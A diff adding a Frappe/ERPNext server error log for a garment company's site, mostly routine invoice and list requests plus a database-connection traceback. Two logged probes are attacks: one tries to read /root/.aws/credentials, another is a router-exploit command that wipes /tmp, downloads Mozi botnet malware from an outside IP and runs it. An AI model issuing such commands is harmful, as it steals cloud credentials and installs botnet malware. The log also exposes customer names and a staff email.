@@ -1,0 +1,554 @@
+2026-04-05 08:12:07,587 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-05 13:20:42,438 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'cmd': 'cat /root/.aws/credentials'}
+2026-04-05 13:23:17,739 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-05 20:00:09,598 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-06 00:02:01,850 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-06 05:11:11,925 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-06 05:34:59,107 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","SAINATH"],["Sales Invoice","status","=","Draft"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-06 05:34:59,712 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'txt': 'SAINATH', 'doctype': 'Customer', 'reference_doctype': 'Sales Invoice', 'page_length': '10', 'link_fieldname': 'customer', 'docname': 'SAINATH', 'fields_to_fetch': '[]', 'cmd': 'frappe.client.validate_link_and_fetch'}
+2026-04-06 05:35:00,166 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'filters': '[["Sales Invoice","customer","=","SAINATH"],["Sales Invoice","status","=","Draft"]]', 'fields': '[]', 'distinct': 'false', 'limit': '1001', 'cmd': 'frappe.desk.reportview.get_count'}
+2026-04-06 05:48:08,760 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-06 05:48:08,775 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-06 05:48:08,785 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-06 05:48:08,794 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-06 06:56:33,559 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-06 08:43:30,267 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","ZR GARMENTS"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-06 08:43:30,517 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'txt': 'ZR GARMENTS', 'doctype': 'Customer', 'reference_doctype': 'Sales Invoice', 'page_length': '10', 'link_fieldname': 'customer', 'docname': 'ZR GARMENTS', 'fields_to_fetch': '[]', 'cmd': 'frappe.client.validate_link_and_fetch'}
+2026-04-06 08:48:02,417 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-06 08:48:02,426 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-06 08:48:02,433 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-06 08:48:02,439 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-06 10:14:47,775 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'docname': 'RAM TRADERS-00067', 'cmd': 'erpnext.accounts.doctype.unreconcile_payment.unreconcile_payment.doc_has_references'}
+2026-04-06 10:14:47,810 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'txt': 'RAM TRADERS', 'doctype': 'Customer', 'reference_doctype': 'Sales Invoice', 'page_length': '10', 'link_fieldname': 'customer', 'docname': 'RAM TRADERS', 'fields_to_fetch': '[]', 'cmd': 'frappe.client.validate_link_and_fetch'}
+2026-04-06 10:16:06,524 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-06 10:16:06,532 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-06 10:16:06,537 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-06 14:16:20,774 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-07 06:34:35,464 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-07 06:35:11,875 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-07 09:01:06,366 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'with_parent': '1', 'cmd': 'frappe.desk.form.load.getdoctype'}
+2026-04-07 09:16:05,041 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-07 10:23:57,415 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'docname': 'BALAJI AGENCY KARANJA-00122-1', 'cmd': 'erpnext.accounts.doctype.unreconcile_payment.unreconcile_payment.doc_has_references'}
+2026-04-07 10:32:03,796 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-07 12:02:43,818 ERROR frappe Could not take error snapshot: (2002, "Can't connect to server on '127.0.0.1' (115)")
+Site: newbgnon
+Form Dict: {'doctype': '', 'report_name': 'Customer Ledger Summary', 'filters': '{"company":"BG GARMENTS NON","from_date":"2026-03-07","to_date":"2026-04-07","cost_center":[],"project":[]}', 'file_type': 'Excel', 'method': 'Export', 'cmd': 'frappe.core.doctype.access_log.access_log.make_access_log'}
+Traceback (most recent call last):
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/app.py", line 121, in application
+    response = frappe.api.handle(request)
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/api/__init__.py", line 63, in handle
+    data = endpoint(**arguments)
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/api/v1.py", line 40, in handle_rpc_call
+    return frappe.handler.handle()
+           ~~~~~~~~~~~~~~~~~~~~~^^
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/handler.py", line 53, in handle
+    data = execute_cmd(cmd)
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/handler.py", line 86, in execute_cmd
+    return frappe.call(method, **frappe.form_dict)
+           ~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/__init__.py", line 1124, in call
+    return fn(*args, **newargs)
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/utils/typing_validations.py", line 36, in wrapper
+    return func(*args, **kwargs)
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/__init__.py", line 512, in wrapper_fn
+    retval = fn(*args, **get_newargs(fn, kwargs))
+  File "/home/oxyiandev/frappe/octopos/env/lib/python3.14/site-packages/tenacity/__init__.py", line 331, in wrapped_f
+    return copy(f, *args, **kw)
+  File "/home/oxyiandev/frappe/octopos/env/lib/python3.14/site-packages/tenacity/__init__.py", line 470, in __call__
+    do = self.iter(retry_state=retry_state)
+  File "/home/oxyiandev/frappe/octopos/env/lib/python3.14/site-packages/tenacity/__init__.py", line 371, in iter
+    result = action(retry_state)
+  File "/home/oxyiandev/frappe/octopos/env/lib/python3.14/site-packages/tenacity/__init__.py", line 393, in <lambda>
+    self._add_action_func(lambda rs: rs.outcome.result())
+                                     ~~~~~~~~~~~~~~~~~^^
+  File "/usr/lib/python3.14/concurrent/futures/_base.py", line 443, in result
+    return self.__get_result()
+           ~~~~~~~~~~~~~~~~~^^
+  File "/usr/lib/python3.14/concurrent/futures/_base.py", line 395, in __get_result
+    raise self._exception
+  File "/home/oxyiandev/frappe/octopos/env/lib/python3.14/site-packages/tenacity/__init__.py", line 473, in __call__
+    result = fn(*args, **kwargs)
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/core/doctype/access_log/access_log.py", line 57, in make_access_log
+    access_log = frappe.get_doc(
+    	{
+    ...<10 lines>...
+    	}
+    )
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/model/utils/__init__.py", line 218, in wrapper
+    return dispatch(args[0])(*args, **kw)
+           ~~~~~~~~~~~~~~~~~^^^^^^^^^^^^^
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/model/document.py", line 140, in get_doc_from_dict
+    if controller := get_controller(data["doctype"]):
+                     ~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/model/base_document.py", line 92, in get_controller
+    site_controllers[doctype] = import_controller(doctype)
+                                ~~~~~~~~~~~~~~~~~^^^^^^^^^
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/model/base_document.py", line 103, in import_controller
+    doctype_info = frappe.db.get_value("DocType", doctype, ("module", "custom", "is_tree"), as_dict=True)
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/database/database.py", line 561, in get_value
+    result = self.get_values(
+    	doctype,
+    ...<13 lines>...
+    	wait=wait,
+    )
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/database/database.py", line 677, in get_values
+    out = query.run(as_dict=as_dict, debug=debug, update=update, run=run, pluck=pluck)
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/query_builder/utils.py", line 131, in execute_query
+    result = frappe.local.db.sql(query, params, *args, **kwargs)  # nosemgrep
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/database/database.py", line 249, in sql
+    self.connect()
+    ~~~~~~~~~~~~^^
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/database/database.py", line 147, in connect
+    self.get_connection()
+    ~~~~~~~~~~~~~~~~~~~^^
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/database/mariadb/mysqlclient.py", line 109, in get_connection
+    conn = self._get_connection()
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/database/mariadb/mysqlclient.py", line 114, in _get_connection
+    return self.create_connection()
+           ~~~~~~~~~~~~~~~~~~~~~~^^
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/database/mariadb/mysqlclient.py", line 117, in create_connection
+    return MySQLdb.connect(**self.get_connection_settings())
+           ~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/home/oxyiandev/frappe/octopos/env/lib/python3.14/site-packages/MySQLdb/__init__.py", line 121, in Connect
+    return Connection(*args, **kwargs)
+  File "/home/oxyiandev/frappe/octopos/env/lib/python3.14/site-packages/MySQLdb/connections.py", line 200, in __init__
+    super().__init__(*args, **kwargs2)
+    ~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^
+MySQLdb.OperationalError: (2002, "Can't connect to server on '127.0.0.1' (115)")
+
+During handling of the above exception, another exception occurred:
+
+Traceback (most recent call last):
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/utils/error.py", line 125, in log_error_snapshot
+    log_error(title=str(exception), defer_insert=True)
+    ~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/utils/error.py", line 64, in log_error
+    error_log = frappe.get_doc(
+    	doctype="Error Log",
+    ...<5 lines>...
+    	metadata=metadata,
+    )
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/model/utils/__init__.py", line 217, in wrapper
+    return func(*args, **kw)
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/model/document.py", line 111, in get_doc
+    return get_doc_from_dict(kwargs)
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/model/document.py", line 140, in get_doc_from_dict
+    if controller := get_controller(data["doctype"]):
+                     ~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/model/base_document.py", line 92, in get_controller
+    site_controllers[doctype] = import_controller(doctype)
+                                ~~~~~~~~~~~~~~~~~^^^^^^^^^
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/model/base_document.py", line 103, in import_controller
+    doctype_info = frappe.db.get_value("DocType", doctype, ("module", "custom", "is_tree"), as_dict=True)
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/database/database.py", line 561, in get_value
+    result = self.get_values(
+    	doctype,
+    ...<13 lines>...
+    	wait=wait,
+    )
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/database/database.py", line 677, in get_values
+    out = query.run(as_dict=as_dict, debug=debug, update=update, run=run, pluck=pluck)
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/query_builder/utils.py", line 131, in execute_query
+    result = frappe.local.db.sql(query, params, *args, **kwargs)  # nosemgrep
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/database/database.py", line 249, in sql
+    self.connect()
+    ~~~~~~~~~~~~^^
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/database/database.py", line 147, in connect
+    self.get_connection()
+    ~~~~~~~~~~~~~~~~~~~^^
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/database/mariadb/mysqlclient.py", line 109, in get_connection
+    conn = self._get_connection()
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/database/mariadb/mysqlclient.py", line 114, in _get_connection
+    return self.create_connection()
+           ~~~~~~~~~~~~~~~~~~~~~~^^
+  File "/home/oxyiandev/frappe/octopos/apps/frappe/frappe/database/mariadb/mysqlclient.py", line 117, in create_connection
+    return MySQLdb.connect(**self.get_connection_settings())
+           ~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "/home/oxyiandev/frappe/octopos/env/lib/python3.14/site-packages/MySQLdb/__init__.py", line 121, in Connect
+    return Connection(*args, **kwargs)
+  File "/home/oxyiandev/frappe/octopos/env/lib/python3.14/site-packages/MySQLdb/connections.py", line 200, in __init__
+    super().__init__(*args, **kwargs2)
+    ~~~~~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^
+MySQLdb.OperationalError: (2002, "Can't connect to server on '127.0.0.1' (115)")
+2026-04-07 12:12:27,002 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'txt': '', 'searchfield': 'name', 'start': '0', 'page_length': '10', 'query': 'erpnext.controllers.queries.item_query', 'filters': '{"supplier":"OHM APPARELS","is_purchase_item":1,"has_variants":0}', 'doctype': 'Item', 'cmd': 'frappe.desk.search.search_widget'}
+2026-04-07 12:12:36,988 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'ctx': '{"items":[{"doctype":"Purchase Invoice Item","name":"new-purchase-invoice-item-tgcswqjivn","child_docname":"new-purchase-invoice-item-tgcswqjivn","item_code":"MIXING PCS FOR BUNDLE","item_group":"Products","qty":132,"stock_qty":132,"uom":"PCS","stock_uom":"PCS","parenttype":"Purchase Invoice","parent":"new-purchase-invoice-hohoktzcao","is_free_item":0,"warehouse":"Stores - BGN","price_list_rate":98,"conversion_factor":1,"discount_percentage":0,"discount_amount":0,"margin_type":"","margin_rate_or_amount":0}],"supplier":"OHM APPARELS","currency":"INR","conversion_rate":1,"price_list":"Standard Buying","price_list_currency":"INR","plc_conversion_rate":1,"company":"BG GARMENTS NON","transaction_date":"2026-04-07","ignore_pricing_rule":0,"doctype":"Purchase Invoice","name":"new-purchase-invoice-hohoktzcao","is_return":0,"update_stock":0,"pos_profile":"","is_internal_supplier":0}', 'doc': '{"docstatus":0,"doctype":"Purchase Invoice","name":"new-purchase-invoice-hohoktzcao","__islocal":1,"__unsaved":1,"owner":"karthika@bggarments.in","naming_series":"ACC-PINV-.YYYY.-","company":"BG GARMENTS NON","posting_date":"2026-04-07","posting_time":"17:24:47","set_posting_time":0,"is_paid":0,"is_return":0,"update_outstanding_for_self":1,"update_billed_amount_in_purchase_order":0,"update_billed_amount_in_purchase_receipt":1,"apply_tds":0,"currency":"INR","use_transaction_date_exchange_rate":0,"buying_price_list":"Standard Buying","price_list_currency":"INR","ignore_pricing_rule":0,"update_stock":0,"is_subcontracted":0,"items":[{"docstatus":0,"doctype":"Purchase Invoice Item","name":"new-purchase-invoice-item-oblgphvjrx","__islocal":1,"__unsaved":1,"owner":"karthika@bggarments.in","stock_uom":"Set","margin_type":"","is_free_item":0,"apply_tds":1,"allow_zero_valuation_rate":0,"use_serial_batch_fields":0,"is_fixed_asset":0,"enable_deferred_expense":0,"include_exploded_items":0,"cost_center":"Main - BGN","page_break":0,"parent":"new-purchase-invoice-hohoktzcao","parentfield":"items","parenttype":"Purchase Invoice","idx":1,"received_qty":0,"qty":22464,"rejected_qty":0,"conversion_factor":1,"stock_qty":22464,"price_list_rate":0,"base_price_list_rate":0,"margin_rate_or_amount":0,"rate_with_margin":0,"discount_amount":0,"distributed_discount_amount":0,"base_rate_with_margin":0,"rate":86.55,"amount":1944259.2,"base_rate":86.55,"base_amount":1944259.2,"stock_uom_rate":86.55,"net_rate":86.55,"net_amount":1944259.2,"base_net_rate":86.55,"base_net_amount":1944259.2,"valuation_rate":0,"sales_incoming_rate":0,"item_tax_amount":0,"landed_cost_voucher_amount":0,"rm_supp_cost":0,"weight_per_unit":0,"total_weight":0,"item_name":"JUNIOR KIDS COTTON WHITE AOP PRINT H/S TOP NET FOLDING SHORTS SET OM-240 O.NO-3132","item_group":"Products","item_code":"JUNIOR KIDS COTTON WHITE AOP PRINT H/S TOP NET FOLDING SHORTS SET OM-240 O.NO-3132","description":"JUNIOR KIDS COTTON WHITE AOP PRINT H/S TOP NET FOLDING SHORTS SET OM-240 O.NO-3132","image":"","uom":"Set","discount_percentage":0,"warehouse":"Stores - BGN","expense_account":"Cost of Goods Sold - BGN","item_tax_rate":"{}"},{"docstatus":0,"doctype":"Purchase Invoice Item","name":"new-purchase-invoice-item-tgcswqjivn","__islocal":1,"__unsaved":1,"owner":"karthika@bggarments.in","stock_uom":"PCS","margin_type":"","is_free_item":0,"apply_tds":1,"allow_zero_valuation_rate":0,"use_serial_batch_fields":1,"is_fixed_asset":0,"enable_deferred_expense":0,"include_exploded_items":0,"cost_center":"Main - BGN","page_break":0,"parent":"new-purchase-invoice-hohoktzcao","parentfield":"items","parenttype":"Purchase Invoice","idx":2,"expense_account":"Cost of Goods Sold - BGN","item_name":"MIXING PCS FOR BUNDLE","item_group":"Products","item_code":"MIXING PCS FOR BUNDLE","description":"MIXING PCS FOR BUNDLE","image":"","received_qty":0,"qty":132,"rejected_qty":0,"uom":"PCS","conversion_factor":1,"stock_qty":132,"price_list_rate":98,"base_price_list_rate":98,"margin_rate_or_amount":0,"rate_with_margin":0,"discount_percentage":0,"discount_amount":0,"distributed_discount_amount":0,"base_rate_with_margin":0,"rate":98,"amount":98,"base_rate":98,"base_amount":98,"stock_uom_rate":98,"net_rate":98,"net_amount":98,"base_net_rate":98,"base_net_amount":98,"valuation_rate":0,"sales_incoming_rate":0,"item_tax_amount":0,"landed_cost_voucher_amount":0,"rm_supp_cost":0,"warehouse":"Stores - BGN","item_tax_rate":"{}","weight_per_unit":0,"total_weight":0}],"taxes":[],"use_company_roundoff_cost_center":0,"disable_rounded_total":0,"ignore_tax_withholding_threshold":0,"override_tax_withholding_entries":0,"tax_withholding_entries":[],"apply_discount_on":"Grand Total","item_wise_tax_details":[],"pricing_rules":[],"supplied_items":[],"allocate_advances_automatically":0,"only_include_allocated_payments":0,"advances":[],"ignore_default_payment_terms_template":0,"payment_schedule":[],"status":"Draft","party_account_currency":"INR","is_opening":"No","group_same_items":0,"on_hold":0,"is_internal_supplier":0,"represents_company":"","is_old_subcontracting_flow":0,"supplier":"OHM APPARELS","conversion_rate":1,"plc_conversion_rate":1,"supplier_name":"OHM APPARELS","credit_to":"Creditors - BGN","due_date":"2026-04-07","billing_address":"","shipping_address":"","base_net_total":1944357.2,"net_total":1944357.2,"base_total":1944357.2,"total":1944357.2,"total_qty":22465,"grand_total":1944357.2,"total_taxes_and_charges":0,"taxes_and_charges_deducted":0,"taxes_and_charges_added":0,"base_grand_total":1944357.2,"base_taxes_and_charges_added":0,"base_taxes_and_charges_deducted":0,"base_total_taxes_and_charges":0,"rounded_total":1944357,"rounding_adjustment":-0.2,"base_rounding_adjustment":-0.2,"base_rounded_total":1944357,"in_words":"","base_in_words":"","base_discount_amount":0,"total_advance":0,"write_off_amount":0,"paid_amount":0,"base_paid_amount":0,"outstanding_amount":1944357,"tax_category":"","language":"en","bill_no":"104","custom_purchase_invoice_no":"3132","bill_date":"2026-04-02","idx":0,"total_net_weight":0,"claimed_landed_cost_amount":0,"additional_discount_percentage":0,"discount_amount":0,"base_write_off_amount":0,"per_received":0}', 'cmd': 'erpnext.stock.get_item_details.apply_price_list'}
+2026-04-07 12:16:06,526 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-07 12:16:06,536 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-07 13:15:07,462 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-07 13:20:22,957 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-07 15:09:47,436 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-07 19:21:38,148 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'next_file': 'netgear.cfg', 'todo': 'syscmd', 'cmd': 'rm -rf /tmp/*;wget http://110.37.45.205:45783/Mozi.m -O /tmp/netgear;sh netgear', 'curpath': '/', 'currentsetting.htm': '1'}
+2026-04-08 02:08:12,854 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-08 08:41:45,109 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-08 08:41:49,739 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-08 08:41:49,874 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-08 08:41:50,019 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-08 10:57:26,390 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {}
+2026-04-08 12:23:51,995 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'docname': 'BUNDY SALES-00158-1', 'cmd': 'erpnext.accounts.doctype.unreconcile_payment.unreconcile_payment.doc_has_references'}
+2026-04-08 12:23:52,162 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'fields': '["`tabSales Invoice`.`name`","`tabSales Invoice`.`owner`","`tabSales Invoice`.`creation`","`tabSales Invoice`.`modified`","`tabSales Invoice`.`modified_by`","`tabSales Invoice`.`_user_tags`","`tabSales Invoice`.`_comments`","`tabSales Invoice`.`_assign`","`tabSales Invoice`.`_liked_by`","`tabSales Invoice`.`docstatus`","`tabSales Invoice`.`idx`","`tabSales Invoice`.`custom_alternative_customer`","`tabSales Invoice`.`custom_lr_number`","`tabSales Invoice`.`custom_location`","`tabSales Invoice`.`posting_date`","`tabSales Invoice`.`total`","`tabSales Invoice`.`net_total`","`tabSales Invoice`.`total_taxes_and_charges`","`tabSales Invoice`.`grand_total`","`tabSales Invoice`.`rounding_adjustment`","`tabSales Invoice`.`rounded_total`","`tabSales Invoice`.`total_advance`","`tabSales Invoice`.`outstanding_amount`","`tabSales Invoice`.`discount_amount`","`tabSales Invoice`.`total_billing_amount`","`tabSales Invoice`.`paid_amount`","`tabSales Invoice`.`change_amount`","`tabSales Invoice`.`write_off_amount`","`tabSales Invoice`.`status`","`tabSales Invoice`.`remarks`","`tabSales Invoice`.`customer_name`","`tabSales Invoice`.`customer`","`tabSales Invoice`.`base_grand_total`","`tabSales Invoice`.`due_date`","`tabSales Invoice`.`company`","`tabSales Invoice`.`currency`","`tabSales Invoice`.`is_return`","`tabSales Invoice`.`_seen`","`tabSales Invoice`.`party_account_currency`"]', 'filters': '[["Sales Invoice","customer","=","BUNDY SALES"]]', 'order_by': '`tabSales Invoice`.`modified` desc', 'start': '0', 'page_length': '20', 'view': 'List', 'group_by': '', 'with_comment_count': '1', 'cmd': 'frappe.desk.reportview.get'}
+2026-04-08 12:23:52,659 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'txt': 'BUNDY SALES', 'doctype': 'Customer', 'reference_doctype': 'Sales Invoice', 'page_length': '10', 'link_fieldname': 'customer', 'docname': 'BUNDY SALES', 'fields_to_fetch': '[]', 'cmd': 'frappe.client.validate_link_and_fetch'}
+2026-04-08 12:23:52,936 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'filters': '[["Sales Invoice","customer","=","BUNDY SALES"]]', 'fields': '[]', 'distinct': 'false', 'limit': '1001', 'cmd': 'frappe.desk.reportview.get_count'}
+2026-04-08 12:24:02,528 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'routes': '[{"creation":"2026-04-08 17:53:51","route":"List/Sales Invoice/List"}]', 'cmd': 'frappe.desk.doctype.route_history.route_history.deferred_insert'}
+2026-04-08 12:25:45,738 ERROR frappe New Exception collected in error log
+Site: newbgnon
